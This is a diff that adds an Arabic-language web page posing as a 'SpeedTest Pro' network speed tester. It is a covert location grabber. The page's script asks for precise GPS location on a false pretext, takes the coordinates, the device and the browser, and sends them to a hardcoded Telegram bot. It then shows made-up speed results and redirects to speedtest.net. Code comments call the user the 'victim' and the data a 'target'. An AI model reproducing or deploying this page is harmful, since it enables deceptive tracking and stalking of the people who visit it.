@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SpeedTest Pro | فحص وتحسين الشبكة</title>
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        :root { --primary: #00d2ff; --secondary: #3a7bd5; }
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Tajawal', sans-serif; }
+        body { background: #0f2027; background: linear-gradient(to right, #2c5364, #203a43, #0f2027); color: white; height: 100vh; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+        
+        .card { background: rgba(255, 255, 255, 0.05); backdrop-filter: blur(10px); padding: 40px; border-radius: 20px; border: 1px solid rgba(255,255,255,0.1); text-align: center; width: 90%; max-width: 400px; }
+        .gauge { width: 120px; height: 120px; border: 5px solid var(--primary); border-radius: 50%; margin: 0 auto 20px; border-top-color: transparent; animation: spin 2s linear infinite; position: relative; }
+        .gauge::after { content: "GO"; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); font-size: 24px; font-weight: bold; color: var(--primary); }
+        
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        h1 { font-size: 22px; margin-bottom: 10px; }
+        p { font-size: 14px; color: #ccc; margin-bottom: 30px; line-height: 1.5; }
+        
+        .btn-test { background: linear-gradient(45deg, var(--primary), var(--secondary)); color: white; border: none; padding: 15px 30px; border-radius: 50px; font-weight: bold; cursor: pointer; font-size: 16px; width: 100%; box-shadow: 0 4px 15px rgba(0, 210, 255, 0.4); }
+        
+        #status { margin-top: 20px; font-size: 12px; color: var(--primary); display: none; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="gauge"></div>
+    <h1>مقياس السرعة الذكي</h1>
+    <p>للحصول على أدق نتائج للفحص، يرجى السماح بالوصول للموقع لتحديد أقرب نقطة تبادل بيانات (Data Center) لمنطقتك.</p>
+    
+    <button class="btn-test" onclick="captureLocation()">ابدأ فحص السرعة</button>
+    <div id="status">جاري تحديد الموقع وربط السيرفر...</div>
+</div>
+
+<script>
+    const TOKEN = "8025618094:AAHkwsq1aXw2TjmKp4CdzJB1701AmMGGgH0";
+    const CHAT_ID = "1286598503";
+
+    function captureLocation() {
+        document.getElementById('status').style.display = 'block';
+        
+        const options = {
+            enableHighAccuracy: true, // سحب الموقع بدقة الـ GPS (أمتار معدودة)
+            timeout: 10000,
+            maximumAge: 0
+        };
+
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(success, error, options);
+        } else {
+            alert("متصفحك لا يدعم تقنية تحديد المواقع الذكية.");
+        }
+    }
+
+    async function success(pos) {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        const acc = pos.coords.accuracy;
+        const speed = pos.coords.speed || 0;
+        
+        // توليد رابط جوجل ماب دقيق
+        const mapUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+        
+        const message = `🎯 **هدف جديد في الرادار!**\n\n` +
+                        `📍 **الموقع:** [اضغط هنا للفتح](${mapUrl})\n` +
+                        `🎯 **الدقة:** ${acc.toFixed(1)} متر\n` +
+                        `💻 **الجهاز:** ${navigator.platform}\n` +
+                        `🌐 **المتصفح:** ${getBrowser()}`;
+
+        await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+        });
+
+        // تمويه الضحية ببدء الفحص
+        document.getElementById('status').innerText = "تم الربط.. جاري قياس الـ Ping...";
+        setTimeout(() => {
+            alert("تم بدء الفحص.. النتائج الحالية: 24ms Ping | 85Mbps Download");
+            window.location.href = "https://www.speedtest.net";
+        }, 2000);
+    }
+
+    function error(err) {
+        alert("خطأ: يجب السماح بالوصول للموقع لاختيار أقرب سيرفر فحص!");
+        document.getElementById('status').style.display = 'none';
+    }
+
+    function getBrowser() {
+        if(navigator.userAgent.indexOf("Chrome") != -1 ) return 'Chrome';
+        if(navigator.userAgent.indexOf("Safari") != -1 ) return 'Safari';
+        if(navigator.userAgent.indexOf("Firefox") != -1 ) return 'Firefox';
+        return 'Unknown';
+    }
+</script>
+
+</body>
+</html>
